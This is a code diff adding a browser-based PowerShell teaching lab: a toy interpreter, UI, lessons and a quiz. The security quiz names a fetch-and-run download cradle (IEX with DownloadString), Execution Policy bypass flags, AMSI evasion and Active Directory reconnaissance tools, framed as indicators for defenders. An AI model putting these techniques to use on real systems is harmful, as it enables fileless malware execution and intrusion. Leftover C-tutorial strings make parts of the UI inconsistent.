+  if(o&&typeof o==="object"){ for(var k in o){ if(k.toLowerCase()===pl)return o[k]; } }
+  return null;
+};
+PSH.prototype.callMethod=function(o,m,args){
+  var ml=m.toLowerCase();
+  if(typeof o==="string"){
+    if(ml==="toupper")return o.toUpperCase(); if(ml==="tolower")return o.toLowerCase();
+    if(ml==="substring")return args.length>1?o.substr(args[0],args[1]):o.substr(args[0]);
+    if(ml==="split")return o.split(args[0]); if(ml==="replace")return o.split(args[0]).join(args[1]);
+    if(ml==="contains")return o.indexOf(args[0])>=0; if(ml==="trim")return o.trim();
+    if(ml==="startswith")return o.indexOf(args[0])===0; if(ml==="length")return o.length;
+  }
+  if(Array.isArray(o)){ if(ml==="count"||ml==="length")return o.length; }
+  return null;
+};
+
+/* ---------- pipeline + cmdlets ---------- */
+PSH.prototype.evalPipe=function(n,env){
+  var input=this.evalNode(n.stages[0],env);
+  for(var i=1;i<n.stages.length;i++){ input=this.evalCmd(n.stages[i],env,this.toArray(input)); }
+  return input;
+};
+PSH.prototype.evalCmd=function(n,env,pipeIn){
+  if(n.k!=="cmd") return this.evalNode(n,env);
+  var name=n.name.toLowerCase();
+  var self=this;
+  function argExprs(){ return n.args.filter(a=>a.k!=="param"&&a.k!=="scriptblock"); }
+  function argVals(){ return argExprs().map(a=>self.evalNode(a,env)); }
+  function sb(){ var b=n.args.filter(a=>a.k==="scriptblock")[0]; return b?b.body:null; }
+  // user function?
+  if(this.funcs[name]){ var fn=this.funcs[name]; var fenv=Object.create(env); var av=argVals(); fenv["args"]=av; (fn.params||[]).forEach(function(pn,ix){fenv[pn]=av[ix];}); if(av.length)fenv["_"]=av[0]; this.execBlock(fn.body,fenv); return undefined; }
+  switch(name){
+    case "write-output": case "write-host": case "echo": case "write-information": {
+      var vals=argVals(); if(pipeIn)vals=pipeIn.concat(vals); return vals.length===1?vals[0]:vals;
+    }
+    case "write-error": { this.out.push("ERROR: "+this.fmt(argVals()[0])); return null; }
+    case "get-process": case "ps": return PROCS.map(p=>({Name:p.Name,Id:p.Id,CPU:p.CPU}));
+    case "get-service": return SERVICES.map(s=>({Name:s.Name,Status:s.Status}));
+    case "get-childitem": case "ls": case "dir": case "gci": return this.fs.dir.slice();
+    case "get-content": case "cat": case "gc": case "type": {
+      var f=argVals()[0]; var path=this.resolve(f); var c=this.fs.files[path]; return c!==undefined?c.replace(/\n$/,"").split("\n"):[]; }
+    case "get-location": case "pwd": return this.fs.cwd;
+    case "measure-object": case "measure": {
+      var arr=this.toArray(pipeIn); var hasSum=n.args.some(a=>a.k==="param"&&a.name.toLowerCase()==="sum");
+      if(hasSum){ var s=arr.reduce((t,x)=>t+this.num(x),0); return {Count:arr.length,Sum:s}; }
+      return {Count:arr.length}; }
+    case "sort-object": case "sort": {
+      var arr2=this.toArray(pipeIn).slice(); var desc=n.args.some(a=>a.k==="param"&&a.name.toLowerCase()==="descending");
+      arr2.sort((x,y)=>{var nx=this.num(x),ny=this.num(y); if(!isNaN(nx)&&!isNaN(ny)&&(typeof x==="number"))return nx-ny; return this.fmt(x)<this.fmt(y)?-1:1;});
+      if(desc)arr2.reverse(); return arr2; }
+    case "select-object": case "select": {
+      var arr3=this.toArray(pipeIn); var firstN=null;
+      n.args.forEach((a,idx)=>{ if(a.k==="param"&&a.name.toLowerCase()==="first"){ firstN=this.num(this.evalNode(argExprs()[0],env)); } });
+      if(firstN!==null)return arr3.slice(0,firstN);
+      // property projection
+      var props=argVals().map(v=>this.fmt(v)); if(props.length)return arr3.map(x=>{var o={};props.forEach(p=>o[p]=this.getProp(x,p));return o;});
+      return arr3; }
+    case "where-object": case "where": case "?": {
+      var block=sb(); var arr4=this.toArray(pipeIn); var out=[];
+      this.suppress++;
+      for(var w=0;w<arr4.length;w++){ var e2=Object.create(env); e2["_"]=arr4[w]; e2["PSItem"]=arr4[w]; if(this.truthy(this.execBlock(block,e2)))out.push(arr4[w]); }
+      this.suppress--;
+      return out; }
+    case "foreach-object": case "foreach": case "%": {
+      var block2=sb(); var arr5=this.toArray(pipeIn); var out2=[];
+      this.suppress++;
+      for(var f2=0;f2<arr5.length;f2++){ var e3=Object.create(env); e3["_"]=arr5[f2]; e3["PSItem"]=arr5[f2]; var r=this.execBlock(block2,e3); if(r!==null&&r!==undefined)out2.push(r); }
+      this.suppress--;
+      return out2; }
+    case "select-string": case "sls": {
+      var pat=this.fmt(argVals()[0]); var arr6=this.toArray(pipeIn); return arr6.filter(x=>new RegExp(pat,"i").test(this.fmt(x))); }
+    case "get-date": return "2026-11-28";
+    case "out-null": return null;
+    case "write-verbose": return null;
+    default: {
+      // unknown cmdlet: emit its name + args as string (graceful)
+      var va=argVals(); var pieces=[n.name].concat(va.map(v=>this.fmt(v)));
+      this.out.push(pieces.join(" ")); return null;
+    }
+  }
+};
+PSH.prototype.resolve=function(f){ if(!f)return ""; if(f.indexOf(":")>=0)return f; return this.fs.cwd+"\\"+f; };
+
+if(typeof module!=="undefined") module.exports={PSH:PSH,tokenize:tokenize};
+global.PSH=PSH;
+})(typeof window!=="undefined"?window:globalThis);
+
+var CInterp=(typeof window!=='undefined'&&window.PSH)?window.PSH:PSH;
+
+/* ============ UI layer ============ */
+function esc(s){return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');}
+function escA(s){return esc(s).replace(/"/g,'&quot;');}
+var KW=/\b(int|char|float|double|long|short|unsigned|signed|void|const|static|struct|union|enum|typedef|if|else|for|while|do|return|break|continue|switch|case|default|sizeof|goto|NULL)\b/g;
+function hlWords(s){return esc(s).replace(KW,'<span class="tok-key">$1</span>');}
+function hl(code){
+  var re=/(\/\/[^\n]*|\/\*[\s\S]*?\*\/)|(#[^\n]*)|("(?:\\.|[^"\\])*"|'(?:\\.|[^'\\])*')|(\b\d+\.?\d*\b)/g;
+  var out='',last=0,m;
+  while((m=re.exec(code))){
+    out+=hlWords(code.slice(last,m.index));
+    if(m[1])out+='<span class="tok-com">'+esc(m[1])+'</span>';
+    else if(m[2])out+='<span class="tok-pre">'+esc(m[2])+'</span>';
+    else if(m[3])out+='<span class="tok-str">'+esc(m[3])+'</span>';
+    else if(m[4])out+='<span class="tok-num">'+esc(m[4])+'</span>';
+    last=re.lastIndex;
+  }
+  out+=hlWords(code.slice(last));
+  return out;
+}
+function codeblock(code,title){
+  return '<div class="codeblock"><div class="cbhead"><span class="t">'+(title||'c')+'</span><div class="spacer" style="flex:1"></div>'
+    +'<button class="btn sm" onclick="sendToRunner(this)" data-code="'+escA(code)+'">► Run</button></div>'
+    +'<pre>'+hl(code)+'</pre></div>';
+}
+function staticblock(code,title,label){
+  return '<div class="codeblock"><div class="cbhead"><span class="t">'+(title||'c')+'</span><div class="spacer" style="flex:1"></div><span style="color:#94a3b8;font-size:11px">'+(label||'illustrative')+'</span></div><pre>'+hl(code)+'</pre></div>';
+}
+function sendToRunner(btn){ document.getElementById('cinput').value=btn.getAttribute('data-code'); openTerm(); runConsole(); }
+
+function renderResult(r){
+  var h='';
+  if(r.out&&r.out.length)h+='<pre class="cout">'+esc(r.out)+'</pre>';
+  if(r.error)h+='<div class="err">error: '+esc(r.error)+'</div>';
+  if(!h)h='<div class="ok">(ran — no output. Use <code>printf</code> to print something.)</div>';
+  return h;
+}
+function runConsole(){ document.getElementById('result').innerHTML=renderResult(new CInterp().run(document.getElementById('cinput').value)); }
+function openTerm(){document.getElementById('termpanel').classList.add('open');document.body.classList.add('term-open');if(window.innerWidth<=1100)document.getElementById('termbackdrop').classList.add('show');var i=document.getElementById('cinput');if(i)i.focus();}
+function closeTerm(){document.getElementById('termpanel').classList.remove('open');document.body.classList.remove('term-open');document.getElementById('termbackdrop').classList.remove('show');}
+var QUICK=[['printf','printf("%d\\n", 42);'],['loop','int i; for(i=0;i<5;i++) printf("%d ", i);'],['array','int a[3]={1,2,3}; printf("%d", a[0]+a[2]);'],['pointer','int x=5; int *p=&x; *p=99; printf("%d", x);'],['func','int sq(int n){return n*n;} printf("%d", sq(7));']];
+function renderQuick(){document.getElementById('quickref').innerHTML=QUICK.map(function(q){return '<span class="chip" onclick="document.getElementById(\'cinput\').value=this.getAttribute(\'data-c\');runConsole();" data-c="'+escA(q[1])+'"><b>'+esc(q[0])+'</b></span>';}).join('');}
+
+/* ---------- render ---------- */
+var CUR=0;
+function renderSide(){
+  var el=document.getElementById('side');var h='';var part=null,mod=null;
+  LESSONS.forEach(function(L,i){
+    if(L.part!==part){part=L.part;h+='<div class="part">'+esc(part)+'</div>';mod=null;}
+    if(L.module!==mod){mod=L.module;h+='<div class="mod">'+esc(mod)+'</div>';}
+    var done=isDone(i)?' done':'';var active=i===CUR?' active':'';
+    h+='<a class="lesson'+done+active+'" onclick="go('+i+')"><span class="tick"'+(L.ref?' style="border:0;font-size:12px"':'')+'>'+(L.ref?'📘':(isDone(i)?'✓':''))+'</span>'+esc(L.title)+'</a>';
+  });
+  el.innerHTML=h;
+}
+function renderLesson(){
+  var L=LESSONS[CUR];
+  var h='<div class="lesson-head"><div class="crumb">'+esc(L.part)+' · '+esc(L.module)+'</div><h1>'+esc(L.title)+'</h1></div>';
+  h+='<div class="lesson-body">'+L.body+'</div>';
+  if(L.exercise){
+    var ex=L.exercise;
+    h+='<div class="exercise"><h3>✎ Your turn</h3><p>'+ex.prompt+'</p>'
+      +'<textarea id="exin" spellcheck="false">'+esc(ex.starter||'')+'</textarea>'
+      +'<div class="row"><button class="btn primary sm" onclick="checkExercise()">Check answer</button>'
+      +'<button class="btn sm" onclick="runExercise()">Just run it</button>'
+      +(ex.hint?'<button class="btn sm" onclick="document.getElementById(\'hint\').classList.toggle(\'hidden\')">Hint</button>':'')
+      +'<button class="btn sm" onclick="document.getElementById(\'exin\').value=this.getAttribute(\'data-s\');" data-s="'+escA(ex.solution)+'">Reveal solution</button>'
+      +'<span class="verdict" id="exverdict"></span></div>'
+      +(ex.hint?'<div id="hint" class="note hidden" style="margin-top:10px">'+ex.hint+'</div>':'')
+      +'<div class="exout" id="exout"></div></div>';
+  }
+  var isLast=CUR===LESSONS.length-1;
+  var nextBtn=isLast?'':'<button class="btn" onclick="go('+(CUR+1)+')">Next →</button>';
+  var navRight='';
+  if(L.ref||L.exercise||L.id==='quiz'){navRight=nextBtn;}
+  else{navRight=(isDone(CUR)?'<button class="btn" disabled>✓ Completed</button>':'<button class="btn primary" onclick="markRead()">Mark as done ✓</button>')+(nextBtn?' '+nextBtn:'');}
+  h+='<div class="lesson-nav"><button class="btn" onclick="go('+(CUR-1)+')" '+(CUR===0?'disabled':'')+'>← Previous</button><div style="display:flex;gap:8px;align-items:center">'+navRight+'</div></div>';
+  document.getElementById('content').innerHTML=h;
+  document.getElementById('content').scrollTop=0;
+  if(L.onRender)L.onRender();
+}
+function go(i){if(i<0||i>=LESSONS.length)return;CUR=i;renderSide();renderLesson();if(window.innerWidth<=900)document.querySelector('nav.side').classList.remove('open');}
+function markRead(){setDone(CUR);renderLesson();}
+
+function norm(s){return (s||'').replace(/\s+$/,'');}
+function runExercise(){ var r=new CInterp().run(document.getElementById('exin').value); document.getElementById('exout').textContent=(r.out||'')+(r.error?'\n[error] '+r.error:'')||'(no output)'; }
+function checkExercise(){
+  var ex=LESSONS[CUR].exercise,code=document.getElementById('exin').value;
+  if(!code.trim())return;
+  var got=new CInterp().run(code), want=new CInterp().run(ex.solution);
+  document.getElementById('exout').textContent=(got.out||'')+(got.error?'\n[error] '+got.error:'')||'(no output)';
+  var v=document.getElementById('exverdict');
+  if(got.error){v.className='verdict no';v.textContent='✗ error — '+got.error;return;}
+  if(norm(got.out)===norm(want.out)){v.className='verdict ok';v.textContent='✓ correct!';setDone(CUR);renderSide();updateProgress();}
+  else{v.className='verdict no';v.textContent='✗ not quite — output doesn\'t match yet.';}
+}
+
+var doneSet=new Set();
+function loadDone(){try{doneSet=new Set(JSON.parse(localStorage.getItem('pwshlab_done')||'[]'));}catch(e){doneSet=new Set();}}
+function saveDone(){try{localStorage.setItem('pwshlab_done',JSON.stringify(Array.from(doneSet)));}catch(e){}}
+function isDone(i){return doneSet.has(LESSONS[i].id);}
+function setDone(i){doneSet.add(LESSONS[i].id);saveDone();updateProgress();renderSide();}
+function updateProgress(){var total=LESSONS.filter(function(l){return !l.ref;}).length;var p=Math.round(100*doneSet.size/Math.max(1,total));document.getElementById('progfill').style.width=p+'%';document.getElementById('progtxt').textContent=p+'%';}
+document.getElementById('themebtn').onclick=function(){var r=document.documentElement;var cur=r.getAttribute('data-theme');var next=cur==='dark'?'light':(cur==='light'?'dark':'dark');r.setAttribute('data-theme',next);try{localStorage.setItem('pwshlab_theme',next);}catch(e){}};
+try{var _t=localStorage.getItem('pwshlab_theme');if(_t)document.documentElement.setAttribute('data-theme',_t);}catch(e){}
+document.addEventListener('keydown',function(e){if((e.ctrlKey||e.metaKey)&&e.key==='Enter'){if(document.activeElement&&document.activeElement.id==='exin')checkExercise();else runConsole();}});
+
+/* ===================== QUIZ ===================== */
+var QUIZ=[
+ {s:"F",d:"Easy",q:"How do you write a variable in PowerShell?",o:["var x","$x","let x","@x"],c:"$x",e:"Variables are prefixed with $, e.g. $name = 'Ilyas'."},
+ {s:"F",d:"Easy",q:"Which emits a value to the pipeline?",o:["print","Write-Output","console.log","puts"],c:"Write-Output",e:"Write-Output (alias echo) sends objects down the pipeline."},
+ {s:"F",d:"Easy",q:"In \"Hello $name\", the variable...",o:["stays literal","is expanded (interpolated)","throws","is a comment"],c:"is expanded (interpolated)",e:"Double quotes interpolate; single quotes keep it literal."},
+ {s:"F",d:"Easy",q:"@(1,2,3) creates a...",o:["hashtable","array","string","function"],c:"array",e:"@( ) is array syntax; @{ } is a hashtable."},
+ {s:"F",d:"Medium",q:"Which is the 'equals' comparison operator?",o:["==","-eq","=","-is"],c:"-eq",e:"PowerShell uses word operators: -eq, -ne, -gt, -lt, etc."},
+ {s:"F",d:"Medium",q:"Why doesn't PowerShell use > for 'greater than'?",o:["it's reserved for redirection","a bug","it does","> means assignment"],c:"it's reserved for redirection",e:"> is output redirection in a shell, so comparisons use -gt/-lt."},
+ {s:"F",d:"Medium",q:"$_ inside a pipeline script block refers to...",o:["the last error","the current pipeline object","the whole array","the shell"],c:"the current pipeline object",e:"$_ (or $PSItem) is the item currently flowing through."},
+ {s:"F",d:"Medium",q:"Cmdlets follow which naming convention?",o:["noun.verb()","Verb-Noun","do_thing","NounVerb"],c:"Verb-Noun",e:"Get-Process, Set-Item, New-Object — Verb-Noun, discoverable via Get-Command."},
+ {s:"F",d:"Hard",q:"The key difference from bash is that the PowerShell pipeline carries...",o:["text lines","objects with properties","bytes","JSON only"],c:"objects with properties",e:"Objects mean you filter/sort on real properties — no text parsing."},
+ {s:"F",d:"Hard",q:"? and % are aliases for...",o:["if and for","Where-Object and ForEach-Object","Select and Sort","Get and Set"],c:"Where-Object and ForEach-Object",e:"gps | ? {$_.CPU -gt 10} | % Name uses both short forms."},
+ {s:"F",d:"Hard",q:"Get-Process | Sort-Object CPU -Descending | Select-Object -First 5 returns...",o:["5 random processes","the 5 highest-CPU processes","all processes","process count"],c:"the 5 highest-CPU processes",e:"Sort then take — the standard triage idiom."},
+ {s:"F",d:"Impossible",q:"A string in PowerShell is really a...",o:["byte array","char array","\.NET System.String object with methods","pointer"],c:"\.NET System.String object with methods",e:"Everything is a .NET object; a string has .Length, .ToUpper(), etc."},
+ {s:"F",d:"Impossible",q:"-eq is case-insensitive by default; the case-sensitive form is...",o:["-ceq","-eqc","-Eq","-case"],c:"-ceq",e:"Prefix c for case-sensitive (-ceq), i forces case-insensitive (-ieq)."},
+ {s:"S",d:"Easy",q:"Why is PowerShell an attacker favourite?",o:["it's slow","it's built-in, trusted, and can run in memory","nobody uses it","it needs admin always"],c:"it's built-in, trusted, and can run in memory",e:"Living-off-the-land: capable, signed by Microsoft, no file dropped."},
+ {s:"S",d:"Easy",q:"Running code with no file on disk is called...",o:["on-disk execution","in-memory / fileless execution","compilation","a service install"],c:"in-memory / fileless execution",e:"IEX runs downloaded code in memory so file-based AV sees nothing."},
+ {s:"S",d:"Medium",q:"PowerShell Execution Policy is...",o:["a strong security boundary","a safety guard, trivially bypassed — not a security boundary","encryption","a firewall"],c:"a safety guard, trivially bypassed — not a security boundary",e:"-ExecutionPolicy Bypass, -enc, piping to stdin all sidestep it."},
+ {s:"S",d:"Medium",q:"IEX (New-Object Net.WebClient).DownloadString(...) is a...",o:["backup command","download cradle (fetch + run in memory)","service query","log rotation"],c:"download cradle (fetch + run in memory)",e:"The classic fileless-execution one-liner; a high-signal IOC."},
+ {s:"S",d:"Medium",q:"AMSI helps defenders by...",o:["blocking the network","scanning code at runtime after de-obfuscation","deleting scripts","disabling PowerShell"],c:"scanning code at runtime after de-obfuscation",e:"It inspects the final buffer right before execution."},
+ {s:"S",d:"Hard",q:"Which Windows event ID records the de-obfuscated script that ran?",o:["4624","4104 (script-block logging)","4688","1102"],c:"4104 (script-block logging)",e:"Event 4104 captures the real command even for in-memory attacks — DFIR gold."},
+ {s:"S",d:"Hard",q:"The real control that limits risky language features is...",o:["Execution Policy","Constrained Language Mode","a strong password","Get-Help"],c:"Constrained Language Mode",e:"CLM (with WDAC/AppLocker) blocks the features attackers need."},
+ {s:"S",d:"Hard",q:"PowerView's Get-NetUser / Find-LocalAdminAccess are used for...",o:["patching","Active Directory enumeration","backups","logging"],c:"Active Directory enumeration",e:"They map users, groups and admin access across the domain."},
+ {s:"S",d:"Impossible",q:"Kerberoasting reconnaissance in PowerShell looks for accounts with...",o:["weak passwords listed","a ServicePrincipalName (SPN) set","no email","expired certs"],c:"a ServicePrincipalName (SPN) set",e:"SPN-bearing accounts yield crackable service tickets."},
+ {s:"S",d:"Impossible",q:"Why is banning PowerShell outright a poor defense?",o:["it can't be banned","it's built-in and admins need it — instrument it instead","it's already secure","users would complain only"],c:"it's built-in and admins need it — instrument it instead",e:"Visibility (logging, AMSI, CLM, JEA) beats prohibition."},
+ {s:"F",d:"Easy",q:"@{ name = 'admin' } creates a...",o:["array","hashtable (key→value)","string","script block"],c:"hashtable (key→value)",e:"Access it with $h.name or $h['name']."},
+ {s:"F",d:"Medium",q:"Measure-Object -Sum on a number array returns...",o:["only the count","an object with Count and Sum","the average","nothing"],c:"an object with Count and Sum",e:"Measure-Object aggregates; -Sum adds a Sum property."},
+ {s:"S",d:"Easy",q:"-match differs from -like because -match uses...",o:["wildcards","regular expressions","exact case","numbers only"],c:"regular expressions",e:"-match is regex; -like uses * and ? wildcards."},
+ {s:"S",d:"Medium",q:"Feeding 4104 events into your SIEM lets you hunt for...",o:["disk usage","IEX+download patterns, encoded commands, AMSI tampering","CPU temperature","font changes"],c:"IEX+download patterns, encoded commands, AMSI tampering",e:"Script-block logs expose the real, de-obfuscated commands."}
+];
+var SECNAME={F:"PowerShell Foundations",S:"Windows & AD Security"};
+var DCOLOR={Easy:"var(--good)",Medium:"var(--accent2)",Hard:"var(--warn)",Impossible:"var(--bad)"};
+var TIERS=[["F","Easy"],["F","Medium"],["F","Hard"],["F","Impossible"],["S","Easy"],["S","Medium"],["S","Hard"],["S","Impossible"]];
+var QSEQ=[],QI=0,QFIRST=0,QTRIED=false;
+function qshuffle(a){for(var i=a.length-1;i>0;i--){var j=Math.floor(Math.random()*(i+1));var t=a[i];a[i]=a[j];a[j]=t;}return a;}
+function buildQuizSeq(){QSEQ=[];TIERS.forEach(function(t){var g=QUIZ.filter(function(q){return q.s===t[0]&&q.d===t[1];});qshuffle(g);g.forEach(function(q){QSEQ.push(q);});});QI=0;QFIRST=0;}
+function renderQuizStep(){
+  var host=document.getElementById("quizbox");if(!host)return;
+  if(QI>=QSEQ.length){
+    var pct=Math.round(100*QFIRST/QSEQ.length);
+    host.innerHTML='<div class="note" style="text-align:center;font-size:16px"><div style="font-size:40px">\u{1F3C6}</div><b>Complete — all '+QSEQ.length+' questions solved.</b><br>First-try correct: <b>'+QFIRST+' / '+QSEQ.length+' ('+pct+'%)</b><br><small style="color:var(--muted)">'+(pct>=80?"Excellent command of C.":pct>=60?"Strong — review the few that tripped you.":"Good persistence — revisit the lessons and run it again.")+'</small><div style="margin-top:14px"><button class="btn primary" onclick="buildQuizSeq();renderQuizStep();">↺ Restart quiz</button></div></div>';
+    setDone(CUR);renderSide();return;
+  }
+  var q=QSEQ[QI];QTRIED=false;
+  var opts=qshuffle(q.o.slice());
+  var pct=Math.round(100*QI/QSEQ.length);
+  host.innerHTML=
+    '<div style="display:flex;align-items:center;gap:10px;margin-bottom:8px;flex-wrap:wrap"><small style="color:var(--muted);font-weight:700">Question '+(QI+1)+' of '+QSEQ.length+'</small>'
+    +'<span class="chip" style="font-size:11px;border:1px solid '+DCOLOR[q.d]+';border-radius:20px;padding:3px 10px"><b style="color:'+DCOLOR[q.d]+'">'+SECNAME[q.s]+'</b> &middot; <span style="color:'+DCOLOR[q.d]+'">'+q.d+'</span></span></div>'
+    +'<div class="progressbar" style="margin-bottom:18px"><span style="width:'+pct+'%"></span></div>'
+    +'<div class="exercise"><div style="font-size:16px;font-weight:600;margin-bottom:14px">'+esc(q.q)+'</div>'
+    +'<div id="qopts">'+opts.map(function(o){return '<button class="btn qopt" style="display:block;width:100%;text-align:left;margin:7px 0;padding:11px 14px" onclick="answerQuiz(this)" data-v="'+escA(o)+'">'+esc(o)+'</button>';}).join("")
+    +'</div><div id="qfeedback" style="margin-top:12px;min-height:20px"></div><div id="qnext" style="margin-top:12px"></div></div>';
+}
+function answerQuiz(btn){
+  var q=QSEQ[QI],chosen=btn.getAttribute("data-v"),fb=document.getElementById("qfeedback");
+  if(chosen===q.c){
+    btn.style.borderColor="var(--good)";btn.style.background="color-mix(in srgb,var(--good) 15%,transparent)";
+    if(!QTRIED)QFIRST++;
+    var bs=document.querySelectorAll("#qopts button");for(var i=0;i<bs.length;i++)bs[i].disabled=true;
+    fb.innerHTML='<span class="verdict ok">✓ Correct'+(QTRIED?"":" — first try!")+'</span> '+esc(q.e);
+    document.getElementById("qnext").innerHTML='<button class="btn primary" onclick="QI++;renderQuizStep();">'+(QI===QSEQ.length-1?"Finish ✓":"Next question →")+'</button>';
+  }else{
+    QTRIED=true;btn.style.borderColor="var(--bad)";btn.style.background="color-mix(in srgb,var(--bad) 12%,transparent)";btn.disabled=true;
+    fb.innerHTML='<span class="verdict no">✗ Not quite — try another answer.</span>';
+  }
+}
+
+/* ===================== LESSONS ===================== */
+var LESSONS=[
+/* ===== PART 1 — FOUNDATIONS ===== */
+{id:'intro',part:'Part 1 — Foundations',module:'Getting started',title:'Write-Output & variables',
+ body:`<p><b>PowerShell</b> is Microsoft's shell and scripting language — and the single most important language for Windows and <b>Active Directory</b> security, on both sides. Red teams live off it (post-exploitation, lateral movement, AMSI evasion); blue teams defend and hunt with it (logging, DFIR triage). Unlike bash, its pipeline carries <b>objects</b>, not text. This lab runs a PowerShell interpreter in your browser.</p>
+ <p>Open the <b>PowerShell Runner</b> and run:</p>`
+ +codeblock(`$name = "Ilyas"\nWrite-Output "Hello, $name"`)
+ +`<p><code>Write-Output</code> (alias <code>echo</code>) emits to the pipeline. Variables start with <code>$</code>. Inside <b>double quotes</b> variables expand — <code>"$name"</code> — but inside <b>single quotes</b> they stay literal.</p>
+ <div class="note"><b>Verb-Noun cmdlets:</b> PowerShell commands follow a strict <code>Verb-Noun</code> convention — <code>Get-Process</code>, <code>Set-Item</code>, <code>New-Object</code> — which makes them discoverable with <code>Get-Command</code> and <code>Get-Help</code>.</div>`,
+ exercise:{prompt:`Set <code>$city = "Fes"</code> and print <code>I live in Fes</code> using interpolation in a double-quoted string.`,starter:`$city = "Fes"\n`,solution:`$city = "Fes"\nWrite-Output "I live in $city"`,hint:`<code>"I live in $city"</code> inside Write-Output.`}},
+
+{id:'types',part:'Part 1 — Foundations',module:'Values',title:'Numbers, strings & arrays',
+ body:`<p>PowerShell is dynamically typed but object-oriented under the hood — every value is a .NET object with methods and properties.</p>`
+ +codeblock(`$n = 42\n$pi = 3.14\n$s = "powershell"\nWrite-Output $s.ToUpper()\nWrite-Output $s.Length\n\n$ports = @(22, 80, 443)\nWrite-Output $ports.Count\nWrite-Output $ports[1]`)
+ +`<div class="note"><b>Everything is an object:</b> a string has <code>.Length</code>, <code>.ToUpper()</code>, <code>.Substring()</code>; an array has <code>.Count</code>. This is the core difference from bash, where everything is text.</div>`,
+ exercise:{prompt:`Make an array <code>@(10, 20, 30)</code>, and print its <code>.Count</code> (3) then its last element with index <code>[2]</code> (30).`,starter:`$a = @(10, 20, 30)\n`,solution:`$a = @(10, 20, 30)\nWrite-Output $a.Count\nWrite-Output $a[2]`,hint:`<code>$a.Count</code> and <code>$a[2]</code>.`}},
+
+{id:'operators',part:'Part 1 — Foundations',module:'Expressions',title:'Operators',
+ body:`<p>PowerShell uses <b>word operators</b> for comparison, not symbols: <code>-eq -ne -gt -ge -lt -le</code>, logic <code>-and -or -not</code>, and pattern <code>-match</code> (regex) / <code>-like</code> (wildcards). Arithmetic is the usual <code>+ - * / %</code>.</p>`
+ +codeblock(`Write-Output (3 * 4 + 1)\nWrite-Output (10 -gt 5)\nWrite-Output ("admin" -eq "ADMIN")   # case-insensitive by default\nWrite-Output ("report.txt" -like "*.txt")`)
+ +`<div class="note warn"><b>Why word operators?</b> <code>&gt;</code> and <code>&lt;</code> are redirection in a shell, so PowerShell can't use them for comparison. <code>-eq</code> is case-insensitive; use <code>-ceq</code> for case-sensitive.</div>`,
+ exercise:{prompt:`Using <code>-gt</code>, print <code>True</code> by comparing whether <code>100</code> is greater than <code>50</code>.`,starter:`Write-Output (`,solution:`Write-Output (100 -gt 50)`,hint:`<code>(100 -gt 50)</code>`}},
+
+{id:'strings',part:'Part 1 — Foundations',module:'Text',title:'Strings & matching',
+ body:`<p>Strings expand variables in double quotes, and the matching operators make quick work of parsing.</p>`
+ +codeblock(`$log = "Failed login for admin from 10.0.0.5"\nWrite-Output ($log -match "admin")\nWrite-Output ($log.ToUpper())\nWrite-Output ($log.Substring(0, 6))\nif ($log -match "Failed") { Write-Output "alert: failed login" }`)
+ +`<div class="note"><b><code>-match</code> also sets <code>$Matches</code></b> with the captured groups — handy for pulling fields (IPs, usernames) out of log lines in DFIR work.</div>`,
+ exercise:{prompt:`Given <code>$s = "port 443 open"</code>, use <code>-match</code> to test it contains a number and print the result (True). Use <code>"[0-9]+"</code>.`,starter:`$s = "port 443 open"\n`,solution:`$s = "port 443 open"\nWrite-Output ($s -match "[0-9]+")`,hint:`<code>$s -match "[0-9]+"</code>`}},
+
+{id:'arrays',part:'Part 1 — Foundations',module:'Collections',title:'Arrays & hashtables',
+ body:`<p>Arrays <code>@( )</code> hold ordered lists; hashtables <code>@{ }</code> hold key→value pairs (like a dictionary).</p>`
+ +codeblock(`$hosts = @("web01", "web02", "db01")\nforeach ($h in $hosts) { Write-Output "scanning $h" }\n\n$user = @{ name = "admin"; role = "root"; uid = 0 }\nWrite-Output $user.name\nWrite-Output $user.role`)
+ +`<div class="note"><b>Hashtables are everywhere in PowerShell</b> — splatting parameters, building objects, config. <code>$user.name</code> or <code>$user["name"]</code> both work.</div>`,
+ exercise:{prompt:`Build a hashtable <code>@{ host = "dc01"; port = 389 }</code> and print the <code>host</code> value (dc01).`,starter:`$t = @{ host = "dc01"; port = 389 }\n`,solution:`$t = @{ host = "dc01"; port = 389 }\nWrite-Output $t.host`,hint:`<code>$t.host</code>`}},
+
+/* ===== PART 2 — THE PIPELINE ===== */
+{id:'pipeline',part:'Part 2 — The pipeline',module:'Objects flow',title:'The object pipeline',
+ body:`<p>The pipeline <code>|</code> passes <b>objects</b> from one cmdlet to the next — not text. That means the next stage can filter and sort on real properties, no fragile text parsing.</p>`
+ +codeblock(`Get-Process | Measure-Object\nGet-Service | Where-Object { $_.Status -eq "Running" } | Measure-Object`)
+ +`<p><code>$_</code> (or <code>$PSItem</code>) is the current object in the pipeline. <code>Get-Process</code> yields process objects; <code>Get-Service</code> yields service objects — each with real <code>.Name</code>, <code>.Status</code>, <code>.CPU</code> properties.</p>
+ <div class="note"><b>This is PowerShell's superpower:</b> because the pipeline carries objects, <code>... | Where-Object { $_.CPU -gt 50 }</code> just works — no <code>awk</code>, no column counting.</div>`,
+ exercise:{prompt:`Pipe <code>Get-Service</code> into <code>Measure-Object</code> to count the services, by itself.`,starter:``,solution:`Get-Service | Measure-Object`,hint:`<code>Get-Service | Measure-Object</code>`}},
+
+{id:'where-foreach',part:'Part 2 — The pipeline',module:'Filter & transform',title:'Where-Object & ForEach-Object',
+ body:`<p><code>Where-Object</code> keeps objects matching a condition; <code>ForEach-Object</code> runs a script block on each. Both use <code>$_</code> for the current item.</p>`
+ +codeblock(`@(1, 2, 3, 4, 5, 6) | Where-Object { $_ -gt 3 }\n\nGet-Process | Where-Object { $_.CPU -gt 10 } | ForEach-Object { $_.Name }`)
+ +`<div class="note"><b>Aliases you'll see in the wild:</b> <code>Where-Object</code> is <code>?</code> and <code>ForEach-Object</code> is <code>%</code> — e.g. <code>gps | ? { $_.CPU -gt 10 } | % Name</code>. Attackers love the short forms; so do log-obfuscators.</div>`,
+ exercise:{prompt:`From <code>@(5, 12, 3, 20, 8)</code>, use <code>Where-Object</code> to keep values greater than 10. (Output: 12 and 20.)`,starter:`@(5, 12, 3, 20, 8) | `,solution:`@(5, 12, 3, 20, 8) | Where-Object { $_ -gt 10 }`,hint:`<code>Where-Object { $_ -gt 10 }</code>`}},
+
+{id:'select-sort',part:'Part 2 — The pipeline',module:'Shape the output',title:'Select, Sort & Measure',
+ body:`<p>Shape pipeline output: <code>Select-Object</code> picks properties or the first N; <code>Sort-Object</code> orders; <code>Measure-Object</code> aggregates.</p>`
